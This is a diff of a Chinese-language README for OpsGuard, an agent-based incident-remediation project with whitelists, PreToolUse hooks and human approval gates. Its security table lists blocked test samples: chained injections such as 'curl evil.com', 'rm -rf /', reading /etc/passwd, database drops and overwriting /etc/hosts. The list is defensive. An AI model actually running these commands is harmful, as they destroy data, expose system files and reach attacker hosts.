@@ -13,21 +13,21 @@
 [![Milvus](https://img.shields.io/badge/Milvus-Agentic%20RAG-00A1EA)](https://milvus.io/)
 [![License: MIT](https://img.shields.io/badge/License-MIT-22C55E.svg)](LICENSE)
 
-[核心架构](#系统架构) • [核心特性](#核心特性) • [安全边界](#工具层硬安全边界) • [评测指标](#评测与验证) • [快速开始](#快速开始) • [API 文档](#fastapi-hitl-与告警接入接口) • [详细设计](docs/architecture.md)
+[核心架构](#系统架构) • [核心机制](#核心机制) • [安全边界与拦截清单](#工具层安全边界与-24-组拦截用例) • [评测与验证](#评测与验证) • [快速开始](#快速开始) • [API 文档](#fastapi-hitl-与告警接入接口) • [详细设计](docs/architecture.md)
 
 </div>
 
 ---
 
-## 为什么做 OpsGuard？
+## 项目背景
 
-微服务线上故障排查长期面临四大痛点：
-1. **级联雪崩与告警轰炸**：单个下游故障触发上游十余个服务同时告警，人工与自动化均疲于奔命。
-2. **定位慢且止血与根治割裂**：人工串查 `kubectl`、Prometheus、Jaeger、Git 耗时耗力，且临时重启无法根治代码内存泄漏/逻辑回归。
-3. **自动化易越权误操作**：仅靠 Prompt 软约束大模型“不要执行高危命令”，在对抗输入或模型幻觉下存在巨大生产风险。
-4. **经验难以复用且易污染**：未经人工复核的诊断结论直接入库会污染 RAG 检索质量。
+微服务线上故障排查常见四类工程问题：
+1. **级联雪崩告警轰炸**：单个下游故障引发上游多个服务同时告警，直接触发 Agent 会造成重复诊断与 Token 浪费。
+2. **定位慢且止血与根治割裂**：人工串查 `kubectl`、Prometheus、Jaeger、Git 链路较长，且临时重启无法修复代码层内存泄漏或逻辑回归。
+3. **自动化越权风险**：仅靠 Prompt 约束大模型“不要执行高危命令”，在对抗输入或模型幻觉下无法保证工具调用边界。
+4. **历史经验未经复核直接入库**：将未验证的诊断输出自动写入向量库，会导致后续 RAG 检索引入错误先验。
 
-**OpsGuard** 基于 **Claude Agent SDK、in-process MCP、Agent Skills、FastAPI、Milvus 与 BGE Embedding**，构建了 **「前置告警收敛 → 诊断止血 → 代码修复提 PR → 飞书 HITL 审批沉淀」** 的生产级安全自愈闭环。
+**OpsGuard** 基于 **Claude Agent SDK、in-process MCP、Agent Skills、FastAPI、Milvus 与 BGE Embedding**，实现了 **「前置告警收敛 → 诊断止血 → 代码修复提 PR → 飞书 HITL 审批沉淀」** 的故障处理闭环。
 
 ---
 
@@ -41,10 +41,10 @@ flowchart TD
     M["in-process MCP Tool<br/>search_past_incidents (Agentic RAG)"] <--> C
     H1["PreToolUse Hook + 锚定正则白名单 + 执行台账"] -.->|硬控线上权限| C
 
-    C --> G{"JSON Schema + Pydantic 校验<br/>& 置信度 >= 阈值?"}
-    G -->|否: 低置信度逃生口| F["飞书交互卡片 + FastAPI HITL 回调"]
-    G -->|online_op 低风险| R1["白名单自动止血 (记录执行台账)"]
-    G -->|online_op 高风险| F
+    C --> G{"JSON Schema + Pydantic 校验<br/>& 置信度 >= 0.6?"}
+    G -->|否: 重试 2 次仍失败 / 超时 / 低置信度| F["飞书交互卡片 + FastAPI HITL 回调"]
+    G -->|online_op 命中白名单| R1["低风险自动止血 (记录执行台账)"]
+    G -->|online_op 高风险 / 有状态组件| F
     G -->|code_fix / 混合根因 also_code_fix| D["修复 Agent (Code-Fix Agent)<br/>clone -> 改码 -> build+test -> 提 PR"]
     H2["PreToolUse Hook (禁线上变更 / 禁强推主干)"] -.-> D
     R1 -->|混合根因: 先止血再根治| D
@@ -57,7 +57,9 @@ flowchart TD
     DB -.-> M
 ```
 
-### HITL 审批与经验沉淀时序
+### 飞书 HITL 双阶段管控时序（事前授权 vs. 事后入库审批）
+
+OpsGuard 将人工介入（HITL）明确拆分为**事前人工决策/执行**与**事后经验入库审批**两道门禁：
 
 ```mermaid
 sequenceDiagram
@@ -71,44 +73,78 @@ sequenceDiagram
 
     Alert->>Conv: 批量 / 级联雪崩告警
     Conv->>Agent: 收敛为根因告警 (+ 上游级联上下文)
-    Agent->>Store: 保存工单 (status=pending_approval)
-    Agent->>Feishu: 推送含「确认沉淀 / 驳回」按钮卡片
-    Note over Feishu,API: 人工审核诊断结论、止血台账与 PR
-    Feishu->>API: POST /webhook/feishu/callback (Approve)
-    API->>Milvus: BGE Embedding 向量化并写入经验库
-    API->>Store: 更新状态 status=indexed
-    API-->>Feishu: 实时刷新卡片状态为「✅ 已确认并入库」
+
+    alt 阶段 A：需事前人工授权/执行（Agent 不自动执行变更、不提 PR）
+        Note over Agent,Feishu: 触发条件：<br/>1) 高风险线上操作（回滚/缩容/改集群/操作 kafka,valkey,milvus,DB）<br/>2) 置信度 < 0.6 或校验/超时降级（feishu_low_confidence）<br/>3) 代码修复本地 build+test 失败（feishu_fix_unverified）
+        Agent->>Store: 落库工单 (status=pending_approval)
+        Agent->>Feishu: 推送告警与建议处置卡片（交由值班工程师事前评估并手动执行）
+    else 低风险白名单止血 / build+test 通过提 PR
+        Note over Agent,Feishu: 仅白名单内无状态重启/删 Pod/调资源会由 Hook 放行并记入执行台账；<br/>代码修复仅推特性分支并提 PR（需人工 Review 合并）
+        Agent->>Store: 落库工单 (status=pending_approval)
+        Agent->>Feishu: 推送结果知会卡片（附执行台账 / PR 链接 + 入库审批按钮）
+    end
+
+    rect rgb(245, 248, 255)
+        Note over Feishu,Milvus: 阶段 B：事后经验入库审批（HITL_APPROVAL_REQUIRED=1 时生效）
+        Feishu->>API: POST /webhook/feishu/callback (Approve / Reject)
+        alt 人工点击「确认沉淀」
+            API->>Milvus: 调用 BGE Embedding 向量化并写入经验库
+            API->>Store: 更新工单状态 status=indexed（Milvus 不可用时记为 approved）
+            API-->>Feishu: 刷新卡片为「✅ 已审批确认并入库」
+        else 人工点击「驳回」
+            API->>Store: 更新工单状态 status=rejected（跳过 Milvus 写入）
+            API-->>Feishu: 刷新卡片为「❌ 已驳回（未入库）」
+        end
+    end
 ```
 
 ---
 
-## 核心特性
+## 核心机制
 
 ### 1. 双 Agent 协同与混合根因「先止血再根治」
-- **诊断 Agent** ([`opsguard/agents/diagnose.py`](opsguard/agents/diagnose.py))：联动 `kubectl`（及本地等价 `docker` 后端）、Prometheus、Jaeger 与 Git 提交历史定位根因；按需加载 `.claude/skills/` 下 4 类排查手册（内存 OOM、依赖故障、CPU 打满、队列积压）；在白名单内自主执行低风险止血并路由处置。
-- **修复 Agent** ([`opsguard/agents/code_fix.py`](opsguard/agents/code_fix.py))：在隔离工作区 clone 仓库、修复源码缺陷、强制执行本地 `build + test` 验证，通过后自动推特性分支并创建 PR；验证失败绝不提 PR，自动降级人工。
-- **混合根因双走** ([`opsguard/orchestrator.py`](opsguard/orchestrator.py))：当故障既需立即止血又需改码根治时（`remediation_type="online_op"` 且 `also_code_fix=true`），先完成白名单止血再触发修复 Agent 提 PR（`auto_remediated_and_code_fix_pr`）。
+- **诊断 Agent** ([`opsguard/agents/diagnose.py`](opsguard/agents/diagnose.py))：联动 `kubectl`（及本地等价 `docker` 后端）、Prometheus、Jaeger 与 Git 提交历史定位根因；通过 `skills="all"` + `setting_sources=["project"]` 按需加载 `.claude/skills/` 下 4 类排查手册（内存 OOM、依赖故障、CPU 打满、队列积压）。
+- **修复 Agent** ([`opsguard/agents/code_fix.py`](opsguard/agents/code_fix.py))：在隔离工作区 clone 仓库、修改源码并强制运行本地 `build + test`。仅在 `verified=true` 时推送特性分支并提 PR；测试未通过时返回 `verified=false` 并路由至 `feishu_fix_unverified`，不创建 PR。
+- **混合根因双走** ([`opsguard/orchestrator.py`](opsguard/orchestrator.py))：当 `remediation_type="online_op"` 且 `also_code_fix=true` 时，先依据执行台账确认止血状态，再触发修复 Agent 提 PR 根治（路由 `auto_remediated_and_code_fix_pr` 或 `online_op_and_code_fix_pr`）。
 
-### 2. 飞书 HITL 审批闭环与真正的 Agentic RAG
-- **飞书交互卡片 + FastAPI 回调审批** ([`opsguard/server.py`](opsguard/server.py), [`opsguard/integrations/feishu.py`](opsguard/integrations/feishu.py), [`opsguard/integrations/hitl_store.py`](opsguard/integrations/hitl_store.py))：工单经人工点击卡片确认后，才由本地 **BGE Embedding (`BAAI/bge-small-zh-v1.5`)** 向量化写入 **Milvus**（HNSW + IP 余弦相似度），杜绝脏数据污染。
-- **in-process MCP 检索工具** ([`opsguard/integrations/rag_tool.py`](opsguard/integrations/rag_tool.py))：封装只读工具 `mcp__aiops_rag__search_past_incidents` 挂载诊断 Agent，由模型自主决策检索时机与查询语句，实现真正的 **Agentic RAG**；Milvus/模型不可用时自动优雅降级为 no-op。
+### 2. 结构化校验与失败降级链路
+- **双层契约校验** ([`opsguard/core/schema.py`](opsguard/core/schema.py))：将手写严格 `DIAGNOSIS_JSON_SCHEMA`（`additionalProperties: false`）传入 SDK `output_format`，同时在 Python 侧用 Pydantic v2 `Diagnosis.model_validate()` 做二次校验。
+- **确定性降级路径** ([`opsguard/agents/diagnose.py`](opsguard/agents/diagnose.py), [`opsguard/core/sdk_runner.py`](opsguard/core/sdk_runner.py))：
+  1. 解析或校验失败时，提取错误摘要构造重试提示词，最多重试 `SCHEMA_RETRY_MAX`（默认 2）次；
+  2. `run_sdk()` 捕获 `asyncio.TimeoutError`、`max_turns`、`max_budget_usd` 及 SDK 异常，统一转为带 `degraded` 标记的字典而非向上抛异常；
+  3. 重试耗尽后调用 `Diagnosis.fallback(reason)` 生成 `confidence=0.0` 的兜底对象（同时仍从执行台账回填已放行的低风险操作）；
+  4. 编排层低置信度门禁检测到 `confidence < CONFIDENCE_THRESHOLD`（默认 `0.6`），路由至 `feishu_low_confidence` 并推送飞书卡片交由人工处理。
 
-### 3. 前置告警收敛与工具层硬安全管控
-- **时间窗口聚合 + 调用链拓扑收敛** ([`opsguard/core/convergence.py`](opsguard/core/convergence.py))：滑动时间窗口内按 `(alertname, service, severity)` 指纹去重聚合；拉取 Jaeger `/api/dependencies` 服务依赖图（不可达时优雅降级至默认拓扑），识别级联雪崩中的上游衍生告警并折叠至下游根因告警的 `converged_context`，避免重复诊断与告警轰炸。
-- **PreToolUse Hook + 锚定正则白名单 + 执行台账** ([`opsguard/core/hooks.py`](opsguard/core/hooks.py), [`opsguard/core/remediation.py`](opsguard/core/remediation.py))：工具层代码硬拦截高危命令、有状态组件操作与 Shell 注入，绝不依赖 Prompt 软约束；执行台账在 Hook 放行瞬间记录，编排层据此判定止血状态。
-- **JSON Schema + Pydantic 校验 + 低置信度逃生口** ([`opsguard/core/schema.py`](opsguard/core/schema.py))：结构化输出校验失败自动重试，耗尽、超时或 `confidence < 0.6` 均平稳降级飞书人工，保障流程永不崩溃。
+### 3. 飞书 HITL 审批门禁与 Agentic RAG
+- **哪些工单需人工确认才入库** ([`opsguard/orchestrator.py`](opsguard/orchestrator.py), [`opsguard/server.py`](opsguard/server.py))：当 `HITL_APPROVAL_REQUIRED=1`（默认开启）时，**所有**完成诊断并生成工单的路由（`auto_remediated`、`feishu_online_op`、`code_fix_pr`、`auto_remediated_and_code_fix_pr`、`feishu_fix_unverified`、`feishu_low_confidence`、`info_only`）都会先以 `status="pending_approval"` 存入 SQLite（[`opsguard/integrations/hitl_store.py`](opsguard/integrations/hitl_store.py)），**不会**自动写入 Milvus；只有人工通过飞书回调（`POST /webhook/feishu/callback`）或管理接口（`POST /tickets/{ticket_id}/approve`）确认后，才调用 `memory.store_ticket()` 以 `BAAI/bge-small-zh-v1.5` 向量化入库。
+- **in-process MCP 检索工具** ([`opsguard/integrations/rag_tool.py`](opsguard/integrations/rag_tool.py))：将 Milvus 检索封装为只读工具 `mcp__aiops_rag__search_past_incidents` 挂载给诊断 Agent，由模型自主决定检索时机与查询语句；若 Milvus 或本地 BGE 模型不可用，`memory.py` 捕获异常并返回空列表/`False`，不影响主流程运行。
+
+### 4. 前置时间窗口聚合与调用链拓扑收敛
+- **实现位置**：[`opsguard/core/convergence.py`](opsguard/core/convergence.py)
+- **时间窗口聚合**：按 `sha256(alertname | service | severity)[:16]` 指纹在 `CONVERGENCE_WINDOW_SECONDS`（默认 60s）内合并重复告警、累计 `aggregated_occurrences` 与 `affected_instances`，并在 `DEDUP_TTL_SECONDS`（默认 1800s）内抑制重复触发。
+- **调用链拓扑收敛**：优先从 Jaeger `/api/dependencies` 拉取 `caller -> callee` 服务依赖图（Jaeger 不可达时回退到 `DEFAULT_TOPOLOGY`）。对同窗口内所有告警服务识别无下游故障的根因服务集合 `root_services`，通过 BFS 将上游衍生告警折叠到对应下游根因告警的 `converged_context`（包含 `affected_upstream` 与 `cascade_path`）。例如 [`alerts/s13_cascade_storm.json`](alerts/s13_cascade_storm.json) 中 `frontend`、`checkout`、`recommendation` 和 2 条 `product-catalog` 告警，经收敛后只触发 **1 次** `product-catalog` 根因诊断。
 
 ---
 
-## 工具层硬安全边界
+## 工具层安全边界与 24 组拦截用例
 
-| 防护维度 | 代码层实现 | 拦截 / 保障范围 |
-|---|---|---|
-| **低风险白名单** | 整行锚定正则 `^...$` + `ALLOWED_TARGETS` | 仅放行 k8s/docker 3 类可逆无状态止血（滚动重启 / 删 Pod 重建 / 抬资源上限） |
-| **命令注入防护** | 锚定匹配 + 换行符阻断 + 链式注入规则 | 100% 拦截 `&&`、`;`、`|`、`$()`、反引号、换行符及 `-n foo;curl ...` flag 注入 |
-| **有状态组件隔离** | 无状态服务白名单强校验 | 严禁自动操作 `kafka` / `valkey` / `redis` / `milvus` / `mysql` / `psql` / `etcd` |
-| **修复 Agent 隔离** | `deny_online_ops` PreToolUse Hook | 禁止一切线上变更、禁止 `rm -rf`、禁止 `git push --force` 与直推 `main`/`master` |
-| **可信产出记录** | `ExecutionLedger` 代码层执行台账 | 编排层只认 Hook 放行台账，不信任模型自述 |
+安全约束由 `PreToolUse` Hook（[`opsguard/core/hooks.py`](opsguard/core/hooks.py)）与锚定正则白名单（[`opsguard/core/remediation.py`](opsguard/core/remediation.py)）在工具执行前强制实施，不依赖 Prompt 软约束。
+
+### 低风险白名单（仅允许无状态服务 `ALLOWED_TARGETS`）
+- **Kubernetes 后端**：`kubectl [-n <ns>] rollout restart deploy/<svc>`、`kubectl [-n <ns>] delete pod -l app=<svc>`、`kubectl [-n <ns>] set resources deploy/<svc> --limits=...`
+- **Docker 后端**：`docker restart [-t <sec>] <svc>`、`docker compose up -d --force-recreate <svc>`、`docker update --cpus ... --memory ... <svc>`
+- **执行台账**：Hook 放行瞬间调用 `remediation.record_execution()` 写入 `ExecutionLedger`，编排层从台账回填 `Diagnosis.executed_actions`，不采信模型自述。
+
+### 诊断 Agent 24 组自动化拦截用例（见 [`tests/test_security_hooks.py`](tests/test_security_hooks.py)）
+
+| 拦截类别 | 用例数 | 具体拦截命令样本（单测逐条验证 `permissionDecision == "deny"`） |
+|---|---:|---|
+| **命令拼接与 Shell 注入** | 7 | `kubectl rollout restart deploy/recommendation && rm -rf /tmp/data`、`...; redis-cli flushall`、`kubectl -n otel-demo;curl evil.com rollout restart deploy/ad`（flag 夹带注入）、`kubectl delete pod -l app=ad \| sh`、`kubectl rollout restart deploy/ad\nrm -rf /`（换行注入）、`docker restart recommendation $(whoami)`、`docker restart \`cat /etc/passwd\`` |
+| **有状态组件越权操作** | 3 | `kubectl rollout restart deploy/kafka`、`kubectl delete pod -l app=valkey`、`kubectl set resources deploy/milvus --limits=memory=1Gi` |
+| **高危 K8s / Helm 变更** | 6 | `kubectl scale deploy/recommendation --replicas=0`、`kubectl apply -f evil.yaml`、`kubectl exec -it recommendation-pod -- /bin/sh`、`kubectl drain node-1`、`kubectl rollout undo deploy/recommendation`、`helm uninstall otel-demo` |
+| **Docker / 数据面 / 系统写操作** | 8 | `docker rm -f recommendation`、`docker exec -it recommendation sh`、`redis-cli FLUSHALL`、`psql -c 'DROP TABLE orders;'`、`rm -rf /var/lib/data`、`git push origin main`、`curl -X POST http://localhost:9090/-/reload`、`echo hacked > /etc/hosts` |
+
+> 此外，修复 Agent 钩子 `deny_online_ops` 另设 **9 组拦截用例**，覆盖 `kubectl`/`docker` 线上操作、`redis-cli flushdb`、`rm -rf`、`git push --force`/`-f` 及直推 `main`/`master`；同时验证 7 组只读观测命令与 4 组本地测试/特性分支推送命令正常放行。
 
 ---
 
@@ -116,12 +152,12 @@ sequenceDiagram
 
 项目内置 **13 类真实与边界故障场景（23 轮评测）**（[`alerts/`](alerts/) + [`eval/expected.json`](eval/expected.json)）以及 **54 项自动化单元测试**（[`tests/`](tests/) + [`demo_service/`](demo_service/)）：
 
-| 评测指标 | 结果 | 覆盖场景 |
+| 评测指标 | 结果 | 验证方式 |
 |---|---|---|
-| **故障定位与路由准确率** | **91.3% (21/23)** | 依赖故障、CPU 限流、队列积压、内存泄漏、低置信度、重复告警、仅告知、混合根因、级联雪崩等 13 类场景 |
+| **故障定位与路由准确率** | **91.3% (21/23)** | 13 类场景 23 轮评测（覆盖依赖、CPU、队列、OOM 泄漏、低置信度、重复告警、仅告知、混合根因、级联雪崩等） |
 | **代码修复验证与 PR 提交率** | **100% (7/7)** | 内存泄漏、排序回归、去重缺陷、混合根因等代码缺陷场景（`build + test` 全过才提 PR） |
-| **高危与注入命令拦截率** | **100%** | 24 组高危运维、有状态越权、Shell 拼接/子命令/flag 注入测试全部拦截 |
-| **CI 单元测试通过率** | **54 / 54** | GitHub Actions 自动校验 Python 3.11 / 3.12、Ruff Lint、Pytest 与 Eval Fixture |
+| **高危与注入命令拦截率** | **100% (24/24 + 9/9)** | [`tests/test_security_hooks.py`](tests/test_security_hooks.py) 参数化单测持续校验 |
+| **CI 自动化测试** | **54 / 54 通过** | GitHub Actions 在 Python 3.11 / 3.12 自动运行 `ruff check`、`pytest` 与 `eval.run --dry-run` |
 
 ---
 
@@ -140,7 +176,7 @@ pip install -r requirements.txt
 cp .env.example .env
 ```
 
-> 鉴权支持本机已登录的 `claude` CLI 或在 `.env` 中设置 `ANTHROPIC_API_KEY`。未配置 `FEISHU_WEBHOOK_URL` 时，交互卡片会自动输出至终端。
+> 鉴权支持本机已登录的 `claude` CLI 或在 `.env` 中设置 `ANTHROPIC_API_KEY`。未配置 `FEISHU_WEBHOOK_URL` 时，交互卡片会直接输出到终端，便于本地演示。
 
 ### 2. 零依赖运行测试与评测集校验
 
@@ -179,12 +215,12 @@ python -m opsguard.run --alerts-batch alerts/s13_cascade_storm.json
 | Method | Endpoint | 说明 |
 |---|---|---|
 | `GET` | `/health` | 健康检查与当前后端/RAG/HITL 开关状态 |
-| `POST` | `/webhook/alert` | 接收单条告警并执行诊断与飞书 HITL 推卡 |
+| `POST` | `/webhook/alert` | 接收单条告警并执行诊断、落库工单与飞书推卡 |
 | `POST` | `/webhook/alerts/batch` | 接收时间窗口批量告警，执行聚合与调用链拓扑收敛后诊断根因 |
 | `POST` | `/webhook/feishu/callback` | 飞书交互卡片回调（支持 `url_verification` 与 Approve/Reject，确认后 BGE 入库 Milvus） |
-| `GET` | `/tickets` | 查询工单列表（支持按 `status=pending_approval\|indexed\|rejected` 过滤） |
+| `GET` | `/tickets` | 查询工单列表（支持按 `status=pending_approval\|approved\|indexed\|rejected` 过滤） |
 | `POST` | `/tickets/{ticket_id}/approve` | 本地/API 人工审批确认并向量化入库 Milvus |
-| `POST` | `/tickets/{ticket_id}/reject` | 驳回工单（不写入经验库） |
+| `POST` | `/tickets/{ticket_id}/reject` | 驳回工单（标记 `rejected`，跳过 Milvus 写入） |
 
 ---
 
